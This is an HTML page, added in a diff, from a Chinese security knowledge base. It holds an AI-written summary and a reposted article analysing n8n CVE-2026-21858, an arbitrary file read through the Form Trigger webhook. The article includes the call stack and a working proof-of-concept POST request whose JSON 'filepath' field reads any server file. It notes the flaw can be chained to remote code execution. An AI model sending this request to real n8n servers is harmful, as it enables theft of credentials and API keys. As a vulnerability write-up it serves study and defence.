@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>n8n CVE-2026-21858 漏洞分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>n8n CVE-2026-21858 漏洞分析</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-09
+ · 作者：SecurityPaper · <a href="https://xz.aliyun.com/news/91066" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+n8n 是当前广受欢迎的开源工作流自动化平台，凭借其 AI Agent 节点与 LangChain 集成能力，已成为构建 AI Agent 与 LLM 应用编排的主流基础设施之一。CVE-2026-21858 是 n8n 中的一个严重漏洞：攻击者可以通过执行某些基于表单（Form）的工作流访问底层服务器上的任意文件，并可与其他历史漏洞组合实现远程代码执行（RCE）。由于大量 AI Agent 部署运行于 n8n 之上，该漏洞直接威胁 AI Agent 平台基础设施安全，可导致工作流中保存的 LLM API 密钥、第三方凭证等敏感数据泄露，甚至使攻击者完全控制承载 AI Agent 的服务器。
+
+时间线：
+- 2026-01-09：漏洞分析文章发布（AI专栏），公开 CVE-2026-21858 的利用原理、调用栈与 PoC。
+
+攻击原理：
+1. n8n 的 Form Trigger 节点通过 webhook（如 /form-test/{workflowId}）接收表单提交，请求体为 JSON 格式，包含 data 与 files 两个字段；官方文档支持以 JSON 格式定义表单（含隐藏字段）。
+2. 服务端在 webhook 处理逻辑中解析 body，将 filesInput 传入 processFiles 处理。
+3. 核心缺陷位于 copyBinaryFile 函数：filePath、fileName 均直接取自客户端提交的 file 对象属性，服务端未对 filePath 做任何路径合法性校验或目录范围限制。
+4. BinaryDataService.copyBinaryFile 直接读取 filePath 指向的文件，返回包含 mimeType、data（文件内容）等属性的 BinaryFileType 对象。
+5. addFormResponseDataToReturnItem 解析该对象并将文件内容纳入工作流返回项，最终以 200 响应回传给攻击者。
+
+攻击详情：
+- 完整调用链：handleRequest → executeWebhook → runWebhook → webhook（FormTriggerV2.node.ts:218）→ formWebhook → prepareFormReturnItem → copyBinaryFile（binary-helper-functions.ts:220 / webhook-context.ts:71）→ BinaryDataService.copyBinaryFile。
+- PoC：向 /form-test/{uuid} 端点发送 Content-Type 为 application/json 的 POST 请求，在 body 的 files.file 中指定任意路径（如 &#34;filepath&#34;: &#34;d:\\test.txt&#34;、&#34;originalFilename&#34;: &#34;test.bin&#34;），即可读取服务器上对应文件的内容。
+- 回显方式：文件内容默认通过 WebSocket 协议传输；若在工作流中配置 Respond 节点，则可在 HTTP 响应中直接回显文件内容。
+- RCE 利用链：作者指出将该任意文件读取漏洞与其此前披露的 n8n 历史漏洞组合，可进一步实现远程代码执行。
+
+攻击特征：
+- 攻击面：暴露 form webhook 的 n8n 实例，攻击者无需复杂前置条件即可触发。
+- 特征 payload：JSON 请求体中 files 字段携带 filepath/originalFilename 属性，且 filepath 指向服务器本地绝对路径，属于典型的服务端任意文件读取（路径未校验）漏洞特征。
+- 危害与影响：任意文件读取可窃取服务器敏感文件、配置、环境变量以及 n8n 工作流凭据库中的 API 密钥；结合历史漏洞可升级为 RCE，实现主机完全沦陷。
+- AI Agent 安全视角：n8n 作为 AI Agent 编排核心平台，此类漏洞一旦被利用，攻击者可劫持/篡改 AI Agent 工作流、窃取 LLM 与第三方服务凭证，并以 Agent 权限横向扩展攻击面，属于 AI Agent 基础设施供应链/平台安全的典型风险。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T01:09:09</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞分析
+首先根据漏洞描述，
+攻击者可以通过执行某些基于表单的工作流来访问底层服务器上的文件
+先创建一个表单试试看看什么情况
+官方文档如下，支持json格式定义表单
+https://docs.n8n.io/integrations/builtin/core-nodes/n8n-nodes-base.form/#including-hidden-fields
+在webhook处下断点
+从body中解析数据，bodyData，files都为json格式的，将filesInput push进了processFiles中
+进入到copyBinaryFile函数，其中filePath，fileName都是file里面的属性
+进入BinaryDataService.copyBinaryFile，直接读取了filePath的文件，返回了文件BinaryFileType对象，其中BinaryFileType包含属性mimiType，data文件内容等
+在addFormResponseDataToReturnItem函数中解析内容并返回
+返回200
+调用栈
+copyBinaryFile (d:\code\js\n8n-n8n-1.116.0\packages\core\src\execution-engine\node-execution-context\utils\binary-helper-functions.ts:220)
+Object.copyBinaryFile (d:\code\js\n8n-n8n-1.116.0\packages\core\src\execution-engine\node-execution-context\webhook-context.ts:71)
+prepareFormReturnItem (d:\code\js\n8n-n8n-1.116.0\packages\nodes-base\nodes\Form\utils\utils.ts:398)
+formWebhook (d:\code\js\n8n-n8n-1.116.0\packages\nodes-base\nodes\Form\utils\utils.ts:616)
+process.processTicksAndRejections (internal/process/task_queues:105)
+await (未知源:0)
+webhook (d:\code\js\n8n-n8n-1.116.0\packages\nodes-base\nodes\Form\v2\FormTriggerV2.node.ts:218)
+runWebhook (d:\code\js\n8n-n8n-1.116.0\packages\cli\src\webhooks\webhook.service.ts:366)
+executeWebhook (d:\code\js\n8n-n8n-1.116.0\packages\cli\src\webhooks\webhook-helpers.ts:469)
+processTicksAndRejections (internal/process/task_queues:105)
+await (未知源:0)
+&lt;anonymous&gt; (d:\code\js\n8n-n8n-1.116.0\packages\cli\src\webhooks\test-webhooks.ts:126)
+executeWebhook (d:\code\js\n8n-n8n-1.116.0\packages\cli\src\webhooks\test-webhooks.ts:123)
+await (未知源:0)
+handleRequest (d:\code\js\n8n-n8n-1.116.0\packages\cli\src\webhooks\webhook-request-handler.ts:66)
+&lt;anonymous&gt; (d:\code\js\n8n-n8n-1.116.0\packages\cli\src\webhooks\webhook-request-handler.ts:257)
+handleRequest (d:\code\js\n8n-n8n-1.116.0\node_modules\.pnpm\router@2.2.0\node_modules\router\lib\layer.js:152)
+next (d:\code\js\n8n-n8n-1.116.0\node_modules\.pnpm\router@2.2.0\node_modules\router\lib\route.js:157)
+dispatch (d:\code\js\n8n-n8n-1.116.0\node_modules\.pnpm\router@2.2.0\node_modules\router\lib\route.js:117)
+handle (d:\code\js\n8n-n8n-1.116.0\node_modules\.pnpm\router@2.2.0\node_modules\router\index.js:435)
+poc如下
+POST /form-test/ea3eef90-8de6-4bb2-a420-65da93cbbad4 HTTP/1.1
+Host: localhost:5678
+Content-Length: 128
+sec-ch-ua-platform: &#34;Windows&#34;
+Accept-Language: zh-CN,zh;q=0.9
+sec-ch-ua: &#34;Chromium&#34;;v=&#34;143&#34;, &#34;Not A(Brand&#34;;v=&#34;24&#34;
+Content-Type: application/json
+
+{
+  &#34;data&#34;: {},
+  &#34;files&#34;: {
+&#34;file&#34;:{
+      &#34;filepath&#34;: &#34;d:\\test.txt&#34;,
+      &#34;originalFilename&#34;: &#34;test.bin&#34;
+  }
+  }
+}
+返回的文件内容是通过websocket协议来传输的
+要想直接回显需要给配置一个Respond
+后面的RCE其实就是配合之前的漏洞来RCE，可以看我之前的投稿
+https://xz.aliyun.com/news/90967
+​</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
